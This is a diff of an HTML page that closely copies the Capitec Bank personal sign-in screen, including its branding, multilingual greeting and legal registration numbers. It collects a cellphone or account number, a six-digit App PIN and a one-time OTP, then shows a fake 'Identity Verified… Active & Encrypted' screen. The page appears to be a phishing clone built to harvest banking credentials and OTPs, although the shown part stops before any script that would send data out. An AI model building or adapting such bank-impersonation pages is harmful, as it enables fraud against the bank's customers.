@@ -1,785 +1,643 @@
 <!DOCTYPE html>
 <html lang="en">
+
 <head>
-  <meta charset="UTF-8" />
-  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>Capitec Personal Sign In</title>
-  <!-- Load Tailwind CSS for responsive layout & utility styling -->
-  <script src="https://cdn.tailwindcss.com"></script>
-  <!-- Load Inter font for clean, modern typography -->
-  <link rel="preconnect" href="https://fonts.googleapis.com" />
-  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
-  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet" />
-  <style>
-    /* Custom typography & decorative greeting texture */
-    body {
-      font-family: 'Inter', -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
-    }
-
-    /* Subtle dot-matrix radial pattern fading into crisp white */
-    .hero-dot-matrix {
-      background-image: radial-gradient(#cbd8e6 1.15px, transparent 1.15px);
-      background-size: 13px 13px;
-      position: relative;
-    }
-
-    .hero-dot-matrix::after {
-      content: "";
-      position: absolute;
-      inset: 0;
-      background: linear-gradient(
-        to bottom,
-        rgba(255, 255, 255, 0.45) 0%,
-        rgba(255, 255, 255, 0.85) 70%,
-        rgba(255, 255, 255, 1) 100%
-      );
-      pointer-events: none;
-    }
-
-    /* Bold patterned red "hello" wordmark inspired by the mobile screen */
-    .hello-wordmark {
-      font-size: 4.65rem;
-      font-weight: 800;
-      line-height: 0.98;
-      letter-spacing: -0.045em;
-      background-image:
-        radial-gradient(circle at 82% 48%, rgba(255, 255, 255, 0.35) 0%, transparent 18%),
-        repeating-linear-gradient(
-          135deg,
-          #e41a23 0px,
-          #e41a23 5px,
-          #b80d14 5px,
-          #b80d14 10px
-        );
-      -webkit-background-clip: text;
-      background-clip: text;
-      color: transparent;
-      display: inline-block;
-      user-select: none;
-    }
-
-    /* Remove native select arrow for custom chevron alignment */
-    .custom-select {
-      appearance: none;
-      -webkit-appearance: none;
-      -moz-appearance: none;
-    }
-
-    /* Smooth view transitions between Sign-In, OTP, and Verified states */
-    .view-panel {
-      transition: opacity 0.25s ease, transform 0.25s ease;
-    }
-
-    .view-hidden {
-      display: none;
-      opacity: 0;
-      transform: translateY(6px);
-    }
-
-    .view-visible {
-      display: block;
-      opacity: 1;
-      transform: translateY(0);
-    }
-
-    /* OTP input box styling */
-    .otp-digit {
-      caret-color: #1b82c4;
-      transition: border-color 0.18s ease, box-shadow 0.18s ease, background-color 0.18s ease, transform 0.12s ease;
-    }
-
-    .otp-digit:focus {
-      border-color: #1b82c4;
-      background-color: #ffffff;
-      box-shadow: 0 0 0 3px rgba(27, 130, 196, 0.15);
-      transform: translateY(-1px);
-    }
-
-    .otp-digit.filled {
-      border-color: #cbd5e1;
-      background-color: #ffffff;
-    }
-
-    .otp-digit.error-shake {
-      border-color: #d91b24;
-      box-shadow: 0 0 0 2px rgba(217, 27, 36, 0.12);
-    }
-  </style>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Capitec Personal Sign In</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link rel="preconnect" href="https://fonts.googleapis.com" />
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet" />
+    <style>
+        body {
+            font-family: 'Inter', -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+        }
+        
+        .hero-dot-matrix {
+            background-image: radial-gradient(#cbd8e6 1.15px, transparent 1.15px);
+            background-size: 13px 13px;
+            position: relative;
+        }
+        
+        .hero-dot-matrix::after {
+            content: "";
+            position: absolute;
+            inset: 0;
+            background: linear-gradient( to bottom, rgba(255, 255, 255, 0.45) 0%, rgba(255, 255, 255, 0.85) 70%, rgba(255, 255, 255, 1) 100%);
+            pointer-events: none;
+        }
+        
+        .hello-wordmark {
+            font-size: 4.65rem;
+            font-weight: 800;
+            line-height: 0.98;
+            letter-spacing: -0.045em;
+            background-image: radial-gradient(circle at 82% 48%, rgba(255, 255, 255, 0.35) 0%, transparent 18%), repeating-linear-gradient( 135deg, #e41a23 0px, #e41a23 5px, #b80d14 5px, #b80d14 10px);
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+            display: inline-block;
+            user-select: none;
+        }
+        
+        .custom-select {
+            appearance: none;
+            -webkit-appearance: none;
+            -moz-appearance: none;
+        }
+        
+        .view-panel {
+            transition: opacity 0.25s ease, transform 0.25s ease;
+        }
+        
+        .view-hidden {
+            display: none;
+            opacity: 0;
+            transform: translateY(6px);
+        }
+        
+        .view-visible {
+            display: block;
+            opacity: 1;
+            transform: translateY(0);
+        }
+        
+        .otp-digit {
+            caret-color: #1b82c4;
+            transition: border-color 0.18s ease, box-shadow 0.18s ease, background-color 0.18s ease, transform 0.12s ease;
+        }
+        
+        .otp-digit:focus {
+            border-color: #1b82c4;
+            background-color: #ffffff;
+            box-shadow: 0 0 0 3px rgba(27, 130, 196, 0.15);
+            transform: translateY(-1px);
+        }
+        
+        .otp-digit.filled {
+            border-color: #cbd5e1;
+            background-color: #ffffff;
+        }
+        
+        .otp-digit.error-shake {
+            border-color: #d91b24;
+            box-shadow: 0 0 0 2px rgba(217, 27, 36, 0.12);
+        }
+    </style>
 </head>
+
 <body class="bg-[#f0f2f5] text-[#333333] min-h-screen flex justify-center antialiased selection:bg-[#1b82c4]/20">
 
-  <!-- Centered Mobile Screen Container (Max-width 430px, full min-height) -->
-  <main class="w-full max-w-[430px] min-h-screen bg-white flex flex-col justify-between shadow-[0_8px_32px_rgba(0,0,0,0.08)] overflow-x-hidden">
-    
-    <!-- Upper Section: Hero + Active View -->
-    <div>
-      <!-- Hero Header with Dot-Matrix Background -->
-      <header class="hero-dot-matrix pt-4 pb-5 px-5">
-        <div class="relative z-10">
-          
-          <!-- Top Navigation Bar -->
-          <div class="relative flex items-center justify-center h-9 mb-4">
-            <!-- Blue Left-Pointing Back Arrow Button -->
-            <button
-              type="button"
-              id="backBtn"
-              aria-label="Go back"
-              class="absolute left-0 p-2 -ml-2 rounded-full text-[#1b82c4] hover:bg-[#1b82c4]/10 active:scale-95 transition-all cursor-pointer"
-            >
-              <svg class="w-6 h-6" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24">
-                <path stroke-linecap="round" stroke-linejoin="round" d="M10.5 19.5L3 12m0 0l7.5-7.5M3 12h18" />
-              </svg>
-            </button>
+    <main class="w-full max-w-[430px] min-h-screen bg-white flex flex-col justify-between shadow-[0_8px_32px_rgba(0,0,0,0.08)] overflow-x-hidden">
 
-            <!-- Centered Blue Pill Badge ("Personal") -->
-            <span class="bg-[#1b82c4] text-white text-[13.5px] font-semibold px-7 py-1.5 rounded-full tracking-wide shadow-xs">
-              Personal
-            </span>
-          </div>
+        <div>
+            <!-- Hero Header -->
+            <header class="hero-dot-matrix pt-4 pb-5 px-5">
+                <div class="relative z-10">
+                    <div class="relative flex items-center justify-center h-9 mb-4">
+                        <button type="button" id="backBtn" aria-label="Go back" class="absolute left-0 p-2 -ml-2 rounded-full text-[#1b82c4] hover:bg-[#1b82c4]/10 active:scale-95 transition-all cursor-pointer">
+                            <svg class="w-6 h-6" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24">
+                                <path stroke-linecap="round" stroke-linejoin="round" d="M10.5 19.5L3 12m0 0l7.5-7.5M3 12h18" />
+                            </svg>
+                        </button>
 
-          <!-- Multilingual Greeting Lockup (Shown on Sign-In Screen) -->
-          <div id="greetingLockup" class="max-w-[295px] mx-auto mt-2 mb-5 text-center" aria-label="Greetings: sawubona, hallo, hello, molo, dumela">
-            <!-- Top Row: sawubona & hallo -->
-            <div class="flex justify-between text-[13px] font-medium text-[#8b929a] px-4 -mb-2">
-              <span>sawubona</span>
-              <span>hallo</span>
-            </div>
+                        <span class="bg-[#1b82c4] text-white text-[13.5px] font-semibold px-7 py-1.5 rounded-full tracking-wide shadow-xs">
+                            Personal
+                        </span>
+                    </div>
 
-            <!-- Center Bold Patterned Red Wordmark -->
-            <div class="hello-wordmark py-1">hello</div>
+                    <!-- Multilingual Greeting Lockup -->
+                    <div id="greetingLockup" class="max-w-[295px] mx-auto mt-2 mb-5 text-center" aria-label="Greetings: sawubona, hallo, hello, molo, dumela">
+                        <div class="flex justify-between text-[13px] font-medium text-[#8b929a] px-4 -mb-2">
+                            <span>sawubona</span>
+                            <span>hallo</span>
+                        </div>
 
-            <!-- Bottom Row: molo & dumela -->
-            <div class="flex justify-between text-[13px] font-medium text-[#b4bbc3] px-2 -mt-1">
-              <span>molo</span>
-              <span>dumela</span>
-            </div>
-          </div>
+                        <div class="hello-wordmark py-1">hello</div>
 
-          <!-- Security SMS Badge Header (Shown on OTP & Verified Screens) -->
-          <div id="otpHeaderBadge" class="hidden max-w-[295px] mx-auto mt-3 mb-2 text-center">
-            <div class="w-16 h-16 mx-auto rounded-2xl bg-[#1b82c4]/10 border border-[#1b82c4]/20 flex items-center justify-center text-[#1b82c4] shadow-xs">
-              <svg id="headerShieldIcon" class="w-8 h-8" fill="none" stroke="currentColor" stroke-width="1.8" viewBox="0 0 24 24">
-                <path stroke-linecap="round" stroke-linejoin="round" d="M10.5 1.5H8.25A2.25 2.25 0 006 3.75v16.5a2.25 2.25 0 002.25 2.25h7.5A2.25 2.25 0 0018 20.25V3.75a2.25 2.25 0 00-2.25-2.25H13.5m-3 0V3h3V1.5m-3 0h3m-3 18.75h3" />
-                <path stroke-linecap="round" stroke-linejoin="round" d="M9.75 11.25l1.5 1.5 3-3" />
-              </svg>
-            </div>
-          </div>
+                        <div class="flex justify-between text-[13px] font-medium text-[#b4bbc3] px-2 -mt-1">
+                            <span>molo</span>
+                            <span>dumela</span>
+                        </div>
+                    </div>
 
-        </div>
-      </header>
+                    <!-- Security SMS Badge Header -->
+                    <div id="otpHeaderBadge" class="hidden max-w-[295px] mx-auto mt-3 mb-2 text-center">
+                        <div class="w-16 h-16 mx-auto rounded-2xl bg-[#1b82c4]/10 border border-[#1b82c4]/20 flex items-center justify-center text-[#1b82c4] shadow-xs">
+                            <svg id="headerShieldIcon" class="w-8 h-8" fill="none" stroke="currentColor" stroke-width="1.8" viewBox="0 0 24 24">
+                                <path stroke-linecap="round" stroke-linejoin="round" d="M10.5 1.5H8.25A2.25 2.25 0 006 3.75v16.5a2.25 2.25 0 002.25 2.25h7.5A2.25 2.25 0 0018 20.25V3.75a2.25 2.25 0 00-2.25-2.25H13.5m-3 0V3h3V1.5m-3 0h3m-3 18.75h3" />
+                                <path stroke-linecap="round" stroke-linejoin="round" d="M9.75 11.25l1.5 1.5 3-3" />
+                            </svg>
+                        </div>
+                    </div>
+                </div>
+            </header>
 
-      <!-- VIEW 1: Main Sign-In Section -->
-      <section id="signinView" class="view-panel view-visible px-5 pt-1 pb-6">
-        <h1 class="text-center text-[21px] font-normal text-[#333333] tracking-[-0.01em] mb-6">
-          How would you like to sign in?
-        </h1>
+            <!-- VIEW 1: Main Sign-In Section -->
+            <section id="signinView" class="view-panel view-visible px-5 pt-1 pb-6">
+                <h1 class="text-center text-[21px] font-normal text-[#333333] tracking-[-0.01em] mb-6">
+                    How would you like to sign in?
+                </h1>
 
-        <!-- Segmented Pill Toggle -->
-        <div
-          class="grid grid-cols-2 rounded-full bg-white border border-[#e5e7eb] shadow-[0_2px_10px_rgba(0,0,0,0.05)] overflow-hidden mb-6"
-          role="tablist"
-          aria-label="Sign-in method"
-        >
-          <button
-            type="button"
-            id="tabAccount"
-            role="tab"
-            aria-selected="false"
-            class="py-3.5 px-3 text-[14.5px] font-medium text-[#333333] bg-white transition-colors duration-200 cursor-pointer focus:outline-none"
-          >
-            Account number
-          </button>
-          <button
-            type="button"
-            id="tabCellphone"
-            role="tab"
-            aria-selected="true"
-            class="py-3.5 px-3 text-[14.5px] font-semibold text-white bg-[#004777] transition-colors duration-200 cursor-pointer focus:outline-none"
-          >
-            Cellphone number
-          </button>
-        </div>
+                <div class="grid grid-cols-2 rounded-full bg-white border border-[#e5e7eb] shadow-[0_2px_10px_rgba(0,0,0,0.05)] overflow-hidden mb-6" role="tablist" aria-label="Sign-in method">
+                    <button type="button" id="tabAccount" role="tab" aria-selected="false" class="py-3.5 px-3 text-[14.5px] font-medium text-[#333333] bg-white transition-colors duration-200 cursor-pointer focus:outline-none">
+                        Account number
+                    </button>
+                    <button type="button" id="tabCellphone" role="tab" aria-selected="true" class="py-3.5 px-3 text-[14.5px] font-semibold text-white bg-[#004777] transition-colors duration-200 cursor-pointer focus:outline-none">
+                        Cellphone number
+                    </button>
+                </div>
 
-        <!-- Sign-In Form -->
-        <form id="signinForm" novalidate class="space-y-4">
-          
-          <!-- Identifier Row (Country Code + Cellphone OR Full-Width Account Number) -->
-          <div class="flex items-stretch gap-3" id="identifierRow">
-            
-            <!-- Country Code Dropdown Box (+27 default) -->
-            <div
-              id="countryCodeWrapper"
-              class="relative flex items-center bg-[#f8f9fa] border border-[#eceef1] rounded-xl px-3.5 min-h-[62px] focus-within:border-[#1b82c4] focus-within:ring-2 focus-within:ring-[#1b82c4]/15 transition-all"
-            >
-              <select
-                id="countryCode"
-                aria-label="Country dialing code"
-                class="custom-select bg-transparent text-[16px] font-medium text-[#333333] pr-6 py-2 cursor-pointer focus:outline-none"
-              >
-                <option value="+27" selected>+27</option>
-                <option value="+254">+254</option>
-                <option value="+267">+267</option>
-                <option value="+264">+264</option>
-                <option value="+263">+263</option>
-                <option value="+44">+44</option>
-                <option value="+1">+1</option>
-              </select>
-              <!-- Downward Chevron -->
-              <svg
-                class="w-4 h-4 text-[#333333] pointer-events-none absolute right-3"
-                fill="none"
-                stroke="currentColor"
-                stroke-width="2.2"
-                viewBox="0 0 24 24"
-              >
-                <path stroke-linecap="round" stroke-linejoin="round" d="M19.5 8.25l-7.5 7.5-7.5-7.5" />
-              </svg>
-            </div>
+                <form id="signinForm" novalidate class="space-y-4">
+                    <div class="flex items-stretch gap-3" id="identifierRow">
+                        <div id="countryCodeWrapper" class="relative flex items-center bg-[#f8f9fa] border border-[#eceef1] rounded-xl px-3.5 min-h-[62px] focus-within:border-[#1b82c4] focus-within:ring-2 focus-within:ring-[#1b82c4]/15 transition-all">
+                            <select id="countryCode" aria-label="Country dialing code" class="custom-select bg-transparent text-[16px] font-medium text-[#333333] pr-6 py-2 cursor-pointer focus:outline-none">
+                                <option value="+27" selected>+27</option>
+                                <option value="+254">+254</option>
+                                <option value="+267">+267</option>
+                                <option value="+264">+264</option>
+                                <option value="+263">+263</option>
+                                <option value="+44">+44</option>
+                                <option value="+1">+1</option>
+                            </select>
+                            <svg class="w-4 h-4 text-[#333333] pointer-events-none absolute right-3" fill="none" stroke="currentColor" stroke-width="2.2" viewBox="0 0 24 24">
+                                <path stroke-linecap="round" stroke-linejoin="round" d="M19.5 8.25l-7.5 7.5-7.5-7.5" />
+                            </svg>
+                        </div>
 
-            <!-- Floating Label Input Card (Cellphone number / Account number) -->
-            <div
-              id="identifierCard"
-              class="flex-1 bg-[#f8f9fa] border border-[#eceef1] rounded-xl px-4 py-2.5 min-h-[62px] flex flex-col justify-center focus-within:border-[#1b82c4] focus-within:ring-2 focus-within:ring-[#1b82c4]/15 transition-all"
-            >
-              <label
-                for="identifierInput"
-                id="identifierLabel"
-                class="text-[12px] font-medium text-[#1b82c4] leading-tight mb-0.5 block"
-              >
-                Cellphone number
-              </label>
-              <input
-                type="tel"
-                id="identifierInput"
-                inputmode="tel"
-                autocomplete="tel-national"
-                placeholder=""
-                aria-label="Cellphone number"
-                class="w-full bg-transparent text-[16px] text-[#333333] placeholder-[#7a828e] focus:outline-none caret-[#1b82c4]"
-              />
-            </div>
+                        <div id="identifierCard" class="flex-1 bg-[#f8f9fa] border border-[#eceef1] rounded-xl px-4 py-2.5 min-h-[62px] flex flex-col justify-center focus-within:border-[#1b82c4] focus-within:ring-2 focus-within:ring-[#1b82c4]/15 transition-all">
+                            <label for="identifierInput" id="identifierLabel" class="text-[12px] font-medium text-[#1b82c4] leading-tight mb-0.5 block">
+                                Cellphone number
+                            </label>
+                            <input type="tel" id="identifierInput" inputmode="tel" autocomplete="tel-national" placeholder="" aria-label="Cellphone number" class="w-full bg-transparent text-[16px] text-[#333333] placeholder-[#7a828e] focus:outline-none caret-[#1b82c4]" />
+                        </div>
+                    </div>
 
-          </div>
+                    <div id="pinCard" class="bg-[#f8f9fa] border border-[#eceef1] rounded-xl px-4 py-3 min-h-[64px] flex flex-col justify-center focus-within:border-[#1b82c4] focus-within:ring-2 focus-within:ring-[#1b82c4]/15 transition-all">
+                        <label for="pinInput" id="pinLabel" class="text-[12px] font-medium text-[#1b82c4] leading-tight mb-0.5 hidden">
+                            App PIN
+                        </label>
+                        <div class="relative flex items-center">
+                            <input type="password" id="pinInput" inputmode="numeric" maxlength="6" autocomplete="current-password" placeholder="App PIN" aria-label="App PIN" class="w-full bg-transparent text-[16px] text-[#333333] placeholder-[#68707a] focus:outline-none pr-10 caret-[#1b82c4]"
+                            />
+                            <button type="button" id="togglePinVisibility" aria-label="Toggle PIN visibility" class="text-[#7a828e] hover:text-[#333333] p-1 rounded-md transition-colors hidden">
+                                <svg id="eyeIcon" class="w-5 h-5" fill="none" stroke="currentColor" stroke-width="1.8" viewBox="0 0 24 24">
+                                    <path stroke-linecap="round" stroke-linejoin="round" d="M2.036 12.322a1.012 1.012 0 010-.639C3.423 7.51 7.36 4.5 12 4.5c4.638 0 8.573 3.007 9.963 7.178.07.207.07.431 0 .639C20.577 16.49 16.64 19.5 12 19.5c-4.638 0-8.573-3.007-9.963-7.178z" />
+                                    <path stroke-linecap="round" stroke-linejoin="round" d="M15 12a3 3 0 11-6 0 3 3 0 016 0z" />
+                                </svg>
+                            </button>
+                        </div>
+                    </div>
 
-          <!-- App PIN Input Card -->
-          <div
-            id="pinCard"
-            class="bg-[#f8f9fa] border border-[#eceef1] rounded-xl px-4 py-3 min-h-[64px] flex flex-col justify-center focus-within:border-[#1b82c4] focus-within:ring-2 focus-within:ring-[#1b82c4]/15 transition-all"
-          >
-            <label
-              for="pinInput"
-              id="pinLabel"
-              class="text-[12px] font-medium text-[#1b82c4] leading-tight mb-0.5 hidden"
-            >
-              App PIN
-            </label>
-            <div class="relative flex items-center">
-              <input
-                type="password"
-                id="pinInput"
-                inputmode="numeric"
-                maxlength="6"
-                autocomplete="current-password"
-                placeholder="App PIN"
-                aria-label="App PIN"
-                class="w-full bg-transparent text-[16px] text-[#333333] placeholder-[#68707a] focus:outline-none pr-10 caret-[#1b82c4]"
-              />
-              <!-- Optional Show/Hide PIN Toggle Icon -->
-              <button
-                type="button"
-                id="togglePinVisibility"
-                aria-label="Toggle PIN visibility"
-                class="text-[#7a828e] hover:text-[#333333] p-1 rounded-md transition-colors hidden"
-              >
-                <svg id="eyeIcon" class="w-5 h-5" fill="none" stroke="currentColor" stroke-width="1.8" viewBox="0 0 24 24">
-                  <path stroke-linecap="round" stroke-linejoin="round" d="M2.036 12.322a1.012 1.012 0 010-.639C3.423 7.51 7.36 4.5 12 4.5c4.638 0 8.573 3.007 9.963 7.178.07.207.07.431 0 .639C20.577 16.49 16.64 19.5 12 19.5c-4.638 0-8.573-3.007-9.963-7.178z" />
-                  <path stroke-linecap="round" stroke-linejoin="round" d="M15 12a3 3 0 11-6 0 3 3 0 016 0z" />
-                </svg>
-              </button>
-            </div>
-          </div>
+                    <div class="pt-3">
+                        <button type="submit" id="continueBtn" class="w-full bg-[#0082c8] hover:bg-[#006da8] active:scale-[0.99] text-white text-[16px] font-semibold py-4 px-5 rounded-lg shadow-xs transition-all cursor-pointer">
+                            Continue
+                        </button>
+                    </div>
 
-          <!-- Bright Blue Continue Button -->
-          <div class="pt-3">
-            <button
-              type="submit"
-              id="continueBtn"
-              class="w-full bg-[#0082c8] hover:bg-[#006da8] active:scale-[0.99] text-white text-[16px] font-semibold py-4 px-5 rounded-lg shadow-xs transition-all cursor-pointer"
-            >
-              Continue
-            </button>
-          </div>
+                    <div id="statusFeedback" role="status" aria-live="polite" class="min-h-[22px] text-center text-[13.5px] font-medium pt-1 transition-opacity"></div>
+                </form>
+            </section>
 
-          <!-- Inline Validation & Status Feedback -->
-          <div
-            id="statusFeedback"
-            role="status"
-            aria-live="polite"
-            class="min-h-[22px] text-center text-[13.5px] font-medium pt-1 transition-opacity"
-          ></div>
+            <!-- VIEW 2: OTP Verification Section -->
+            <section id="otpView" class="view-panel view-hidden px-5 pt-1 pb-6" aria-labelledby="otpHeading">
+                <div class="text-center mb-6">
+                    <h1 id="otpHeading" class="text-[22px] font-medium text-[#333333] tracking-[-0.01em] mb-2">
+                        Enter OTP
+                    </h1>
+                    <p class="text-[14px] leading-relaxed text-[#68707a] max-w-[320px] mx-auto">
+                        We sent a 6-digit One-Time PIN to
+                        <span id="otpDestination" class="block font-semibold text-[#333333] mt-0.5">+27 ••• ••• 4567</span>
+                    </p>
+                </div>
 
-        </form>
-      </section>
+                <form id="otpForm" novalidate>
+                    <div class="grid grid-cols-6 gap-2.5 max-w-[340px] mx-auto mb-5" role="group" aria-label="6-digit One-Time PIN">
+                        <input type="text" inputmode="numeric" maxlength="1" autocomplete="one-time-code" aria-label="OTP digit 1" class="otp-digit w-full h-14 text-center text-[22px] font-bold text-[#004777] bg-[#f8f9fa] border border-[#eceef1] rounded-xl focus:outline-none"
+                            data-index="0" />
+                        <input type="text" inputmode="numeric" maxlength="1" aria-label="OTP digit 2" class="otp-digit w-full h-14 text-center text-[22px] font-bold text-[#004777] bg-[#f8f9fa] border border-[#eceef1] rounded-xl focus:outline-none" data-index="1" />
+                        <input type="text" inputmode="numeric" maxlength="1" aria-label="OTP digit 3" class="otp-digit w-full h-14 text-center text-[22px] font-bold text-[#004777] bg-[#f8f9fa] border border-[#eceef1] rounded-xl focus:outline-none" data-index="2" />
+                        <input type="text" inputmode="numeric" maxlength="1" aria-label="OTP digit 4" class="otp-digit w-full h-14 text-center text-[22px] font-bold text-[#004777] bg-[#f8f9fa] border border-[#eceef1] rounded-xl focus:outline-none" data-index="3" />
+                        <input type="text" inputmode="numeric" maxlength="1" aria-label="OTP digit 5" class="otp-digit w-full h-14 text-center text-[22px] font-bold text-[#004777] bg-[#f8f9fa] border border-[#eceef1] rounded-xl focus:outline-none" data-index="4" />
+                        <input type="text" inputmode="numeric" maxlength="1" aria-label="OTP digit 6" class="otp-digit w-full h-14 text-center text-[22px] font-bold text-[#004777] bg-[#f8f9fa] border border-[#eceef1] rounded-xl focus:outline-none" data-index="5" />
+                    </div>
 
-      <!-- VIEW 2: OTP Verification Section -->
-      <section id="otpView" class="view-panel view-hidden px-5 pt-1 pb-6" aria-labelledby="otpHeading">
-        <div class="text-center mb-6">
-          <h1 id="otpHeading" class="text-[22px] font-medium text-[#333333] tracking-[-0.01em] mb-2">
-            Enter OTP
-          </h1>
-          <p class="text-[14px] leading-relaxed text-[#68707a] max-w-[320px] mx-auto">
-            We sent a 6-digit One-Time PIN to
-            <span id="otpDestination" class="block font-semibold text-[#333333] mt-0.5">+27 ••• ••• 4567</span>
-          </p>
+                    <div class="text-center mb-6">
+                        <p id="resendTimerText" class="text-[13.5px] text-[#7a828e]">
+                            Resend OTP in <span id="otpCountdown" class="font-semibold text-[#004777] tabular-nums">00:45</span>
+                        </p>
+                        <button type="button" id="resendOtpBtn" class="hidden text-[14px] font-semibold text-[#1b82c4] hover:text-[#004777] underline underline-offset-4 transition-colors cursor-pointer">
+                            Resend OTP
+                        </button>
+                    </div>
+
+                    <button type="submit" id="verifyOtpBtn" class="w-full bg-[#0082c8] hover:bg-[#006da8] active:scale-[0.99] text-white text-[16px] font-semibold py-4 px-5 rounded-lg shadow-xs transition-all cursor-pointer flex items-center justify-center gap-2">
+                        <span id="verifyBtnLabel">Verify</span>
+                        <svg id="verifySpinner" class="hidden w-5 h-5 animate-spin text-white" fill="none" viewBox="0 0 24 24">
+                            <circle class="opacity-25" cx="12" cy="12" r="10" stroke="currentColor" stroke-width="3"></circle>
+                            <path class="opacity-75" fill="currentColor" d="M4 12a8 8 0 018-8v4a4 4 0 00-4 4H4z"></path>
+                        </svg>
+                    </button>
+
+                    <div id="otpFeedback" role="status" aria-live="polite" class="min-h-[24px] text-center text-[13.5px] font-medium mt-3 transition-opacity"></div>
+                </form>
+            </section>
+
+            <!-- VIEW 3: Verified Confirmation Screen -->
+            <section id="verifiedView" class="view-panel view-hidden px-5 pt-2 pb-8 text-center">
+                <div class="w-16 h-16 mx-auto mb-4 rounded-full bg-emerald-50 border border-emerald-200 flex items-center justify-center text-emerald-600">
+                    <svg class="w-8 h-8" fill="none" stroke="currentColor" stroke-width="2.4" viewBox="0 0 24 24">
+                        <path stroke-linecap="round" stroke-linejoin="round" d="M4.5 12.75l6 6 9-13.5" />
+                    </svg>
+                </div>
+
+                <h2 class="text-[22px] font-semibold text-[#333333] mb-2">
+                    Identity Verified
+                </h2>
+                <p class="text-[14px] text-[#68707a] max-w-[300px] mx-auto mb-6 leading-relaxed">
+                    You have successfully signed in to your <span class="font-semibold text-[#004777]">Capitec Personal</span> profile.
+                </p>
+
+                <div class="bg-[#f8f9fa] border border-[#eceef1] rounded-xl p-4 mb-6 text-left space-y-2 text-[13.5px]">
+                    <div class="flex justify-between">
+                        <span class="text-[#7a828e]">Sign-in method</span>
+                        <span id="verifiedMethodSummary" class="font-semibold text-[#333333]">Cellphone number</span>
+                    </div>
+                    <div class="flex justify-between">
+                        <span class="text-[#7a828e]">Account holder</span>
+                        <span id="verifiedIdentifierSummary" class="font-semibold text-[#333333]">+27 ••• ••• 4567</span>
+                    </div>
+                    <div class="flex justify-between">
+                        <span class="text-[#7a828e]">Session status</span>
+                        <span class="font-semibold text-emerald-600">Active &amp; Encrypted</span>
+                    </div>
+                </div>
+
+                <button type="button" id="signOutBtn" class="w-full bg-[#004777] hover:bg-[#00365c] active:scale-[0.99] text-white text-[15.5px] font-semibold py-4 px-5 rounded-lg shadow-xs transition-all cursor-pointer">
+                    Sign out / Back to Sign in
+                </button>
+            </section>
         </div>
 
-        <form id="otpForm" novalidate>
-          <!-- 6 Individual Rounded OTP Digit Boxes -->
-          <div
-            class="grid grid-cols-6 gap-2.5 max-w-[340px] mx-auto mb-5"
-            role="group"
-            aria-label="6-digit One-Time PIN"
-          >
-            <input
-              type="text"
-              inputmode="numeric"
-              maxlength="1"
-              autocomplete="one-time-code"
-              aria-label="OTP digit 1"
-              class="otp-digit w-full h-14 text-center text-[22px] font-bold text-[#004777] bg-[#f8f9fa] border border-[#eceef1] rounded-xl focus:outline-none"
-              data-index="0"
-            />
-            <input
-              type="text"
-              inputmode="numeric"
-              maxlength="1"
-              aria-label="OTP digit 2"
-              class="otp-digit w-full h-14 text-center text-[22px] font-bold text-[#004777] bg-[#f8f9fa] border border-[#eceef1] rounded-xl focus:outline-none"
-              data-index="1"
-            />
-            <input
-              type="text"
-              inputmode="numeric"
-              maxlength="1"
-              aria-label="OTP digit 3"
-              class="otp-digit w-full h-14 text-center text-[22px] font-bold text-[#004777] bg-[#f8f9fa] border border-[#eceef1] rounded-xl focus:outline-none"
-              data-index="2"
-            />
-            <input
-              type="text"
-              inputmode="numeric"
-              maxlength="1"
-              aria-label="OTP digit 4"
-              class="otp-digit w-full h-14 text-center text-[22px] font-bold text-[#004777] bg-[#f8f9fa] border border-[#eceef1] rounded-xl focus:outline-none"
-              data-index="3"
-            />
-            <input
-              type="text"
-              inputmode="numeric"
-              maxlength="1"
-              aria-label="OTP digit 5"
-              class="otp-digit w-full h-14 text-center text-[22px] font-bold text-[#004777] bg-[#f8f9fa] border border-[#eceef1] rounded-xl focus:outline-none"
-              data-index="4"
-            />
-            <input
-              type="text"
-              inputmode="numeric"
-              maxlength="1"
-              aria-label="OTP digit 6"
-              class="otp-digit w-full h-14 text-center text-[22px] font-bold text-[#004777] bg-[#f8f9fa] border border-[#eceef1] rounded-xl focus:outline-none"
-              data-index="5"
-            />
-          </div>
-
-          <!-- Resend Countdown Timer & Action Link -->
-          <div class="text-center mb-6">
-            <p id="resendTimerText" class="text-[13.5px] text-[#7a828e]">
-              Resend OTP in <span id="otpCountdown" class="font-semibold text-[#004777] tabular-nums">00:45</span>
+        <!-- Bottom Legal Disclaimer Footer -->
+        <footer class="px-5 pt-4 pb-6 text-center text-[11.5px] leading-[1.45] text-[#6e7680] bg-[#f8f9fa]/70 border-t border-[#eceef1]">
+            <p>
+                Capitec Bank is an authorised financial services provider (FSP 46669) and registered credit provider (NCRCP13).
             </p>
-            <button
-              type="button"
-              id="resendOtpBtn"
-              class="hidden text-[14px] font-semibold text-[#1b82c4] hover:text-[#004777] underline underline-offset-4 transition-colors cursor-pointer"
-            >
-              Resend OTP
-            </button>
-          </div>
+            <p class="mt-0.5">
+                Capitec Bank Limited Reg No: 1980/003695/06
+            </p>
+        </footer>
 
-          <!-- Primary Blue Verify Button -->
-          <button
-            type="submit"
-            id="verifyOtpBtn"
-            class="w-full bg-[#0082c8] hover:bg-[#006da8] active:scale-[0.99] text-white text-[16px] font-semibold py-4 px-5 rounded-lg shadow-xs transition-all cursor-pointer flex items-center justify-center gap-2"
-          >
-            <span id="verifyBtnLabel">Verify</span>
-            <svg id="verifySpinner" class="hidden w-5 h-5 animate-spin text-white" fill="none" viewBox="0 0 24 24">
-              <circle class="opacity-25" cx="12" cy="12" r="10" stroke="currentColor" stroke-width="3"></circle>
-              <path class="opacity-75" fill="currentColor" d="M4 12a8 8 0 018-8v4a4 4 0 00-4 4H4z"></path>
-            </svg>
-          </button>
+    </main>
 
-          <!-- OTP Inline Validation / Toast Feedback -->
-          <div
-            id="otpFeedback"
-            role="status"
